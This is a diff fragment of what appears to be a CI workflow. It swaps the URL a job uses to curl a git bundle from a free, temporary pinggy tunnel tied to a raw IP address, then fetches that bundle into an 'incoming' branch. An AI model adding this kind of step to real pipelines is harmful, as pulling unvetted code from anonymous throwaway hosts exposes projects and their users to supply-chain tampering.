@@ -11,7 +11,7 @@ jobs:
         with:
           fetch-depth: 0
       - run: |
-          curl -sS -H "X-Pinggy-No-Screen: true" -o /tmp/x.bundle "https://ylodb-15-204-162-119.run.pinggy-free.link/v148.bundle"
+          curl -sS -H "X-Pinggy-No-Screen: true" -o /tmp/x.bundle "https://zqsyn-15-204-162-119.run.pinggy-free.link/v148b.bundle"
           ls -la /tmp/x.bundle
           git fetch origin main
           git fetch /tmp/x.bundle main:incoming
